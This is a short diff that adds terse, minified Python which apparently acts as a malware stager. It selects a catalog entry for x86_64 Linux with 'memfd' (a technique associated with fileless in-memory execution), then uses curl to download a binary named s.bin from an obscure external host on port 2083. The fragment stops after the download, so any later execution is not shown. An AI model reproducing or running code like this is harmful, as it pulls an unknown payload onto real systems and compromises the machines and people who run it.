@@ -1,0 +1,13 @@
+ if E is None:
+  for e in A:
+   s=json.dumps(e)
+   if 'x86_64' in s and 'linux' in s and 'memfd' in s:E=e
+ if E is None and A:E=A[0]
+except Exception as ex:
+ P('CATERR '+str(ex))
+if E is None:
+ P('CAT '+C[:1200]);sys.exit(0)
+P('ENT '+json.dumps(E)[:500])
+time.sleep(5)
+S=B+'/s.bin'
+sh('curl -s -m 180 -o '+Q+S+Q+' '+Q+'https://ddoo.tmptmptmpdd222.com:2083/'+E['cdn_path']+Q)
